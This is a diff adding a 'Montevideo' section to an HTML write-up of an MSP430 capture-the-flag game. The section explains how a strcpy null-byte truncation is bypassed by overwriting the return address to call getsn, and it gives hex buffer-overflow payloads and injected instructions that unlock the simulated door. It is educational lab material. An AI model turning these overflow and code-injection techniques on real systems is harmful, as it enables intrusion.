@@ -69,6 +69,7 @@
 <li><a href="#johannesburg" id="id1">Johannesburg</a></li>
 <li><a href="#reykjavik" id="id2">Reykjavik</a></li>
 <li><a href="#whitehorse" id="id3">Whitehorse</a></li>
+<li><a href="#montevideo" id="id4">Montevideo</a></li>
 </ul>
 </aside>
 <p></p>
@@ -318,6 +319,67 @@ push #0x7f</pre>
 Go back to the world map to see what new warehouses they find.
 The CPU completed in 5178 cycles.</pre>
 <p>Let's GO!</p>
+</section>
+<section id="montevideo">
+<h2><a href="#montevideo">Montevideo</a></h2>
+<p>That stuff is fun.</p>
+<p>Again, the challenge has a similar look. Right off the bat, I noticed the addition
+of the <cite>strcpy</cite> call into the <cite>login</cite> function:</p>
+<pre class="m-code">451a:  b012 dc45      call    #0x45dc &lt;strcpy&gt;</pre>
+<p>This already got me thinking, maybe we can exploit the null delimiter in this
+challenge. The rest of the <cite>login</cite> function seemed mostly the same as <cite>Whitehorse</cite>,
+so I decided to just try the solution from that problem (after tweaking the addresses).</p>
+<p>And there we have it, our buffer gets truncated after the null bytes (<cite>0x00</cite>).</p>
+<p>We can make a quick validation by sending a dummy <cite>0x41411000104141</cite>. I tried
+passing non-ASCII bytes (<cite>0x10</cite> s) just in case more involved filtering was going on.</p>
+<p>Rigth after the prompt, we can read <cite>0x2400</cite> and see our input perfectly:</p>
+<pre class="m-code">&gt; r 2400
+   2400:   4141 1000 1041 4100  AA...AA.
+   2408:   0000 0000 0000 0000  ........
+   2410:   0000 0000 0000 0000  ........
+   2418:   0000 0000 0000 0000  ........</pre>
+<p>Stopping right before the <cite>sp+10</cite> instruction at the end of <cite>login</cite>, we can
+see that not only is our input truncated by the copy, our initial buffer is
+also flushed (presumably by the newly added <cite>memset</cite>).</p>
+<pre class="m-code">&gt; r 2400
+   2400:   0000 0000 0000 0000  ........
+   2408:   0000 0000 0000 0000  ........
+   2410:   0000 0000 0000 0000  ........
+   2418:   0000 0000 0000 0000  ........
+
+&gt; r sp
+   43ee:   4141 1000 0000 0000  AA......
+   43f6:   0000 0000 0000 0000  ........
+   43fe:   3c44 3140 0044 1542  &lt;D1@.D.B
+   4406:   5c01 75f3 35d0 085a  \.u.5..Z</pre>
+<p>After spending a couple minutes thinking of ways to pass our unlocking payload
+(which will invariably contain a null byte since we must pass <cite>0x007f</cite> to the
+<cite>INT</cite> function), I couldn't figure out a way. Maybe it's possible by somehow
+having it at the end, but I couldn't see how we could chain the instructions we
+need for the door to unlock.</p>
+<p>So I had another idea, what if instead we reuse the same instruction injection
+technique, but to call <cite>getsn</cite>, the function that prompts us to pass the initial buffer.</p>
+<p>That way, we could pass null bytes while also preventing <cite>memset</cite> from being called.</p>
+<p>Being extra careful not passing any null bytes to our initial buffer (requires
+padding, changing the buffer size and address of the subsequent <cite>getsn</cite> call),
+we get something that looks like this:</p>
+<pre class="m-code"><span class="o">&gt;&gt;&gt;</span> <span class="nb">print</span><span class="p">((</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span><span class="o">*</span><span class="mi">16</span> <span class="o">+</span> <span class="nb">bytearray</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="s2">&quot;0244 4141 3e40 1010 3f40 2024 b012 a045 b012 2024&quot;</span><span class="p">))</span><span class="o">.</span><span class="n">hex</span><span class="p">())</span>
+<span class="o">&gt;&gt;&gt;</span> <span class="s1">&#39;41414141414141414141414141414141024441413e4010103f402024b012a045b0122024&#39;</span></pre>
+<p>where <cite>0x4402</cite> is the injected <cite>pc</cite> address, the 3 following instructions where
+ripped off from <cite>login</cite> to call <cite>getsn</cite> (see below) and finally we set a call
+to the next buffer we'll pass.</p>
+<pre class="m-code">4508:  3e40 3000      mov     #0x30, r14
+450c:  3f40 0024      mov     #0x2400, r15
+4510:  b012 a045      call    #0x45a0 &lt;getsn&gt;</pre>
+<p>Reusing our unlock payload but with a tweaked address:</p>
+<pre class="m-code"><span class="o">&gt;&gt;&gt;</span> <span class="nb">print</span><span class="p">(</span><span class="nb">bytearray</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="s2">&quot;3012 7f00 b012 4c45&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">hex</span><span class="p">())</span>
+<span class="o">&gt;&gt;&gt;</span> <span class="s1">&#39;30127f00b0124c45&#39;</span></pre>
+<p>It works!</p>
+<pre>Our operatives are entering the building.
+Go back to the world map to see what new warehouses they find.
+The CPU completed in 6924 cycles.</pre>
+<p>I honestly doubt this was the intended way to solve the challenge, but it seems
+to work just fine.</p>
 </section>
 <!-- /content -->
         </div>
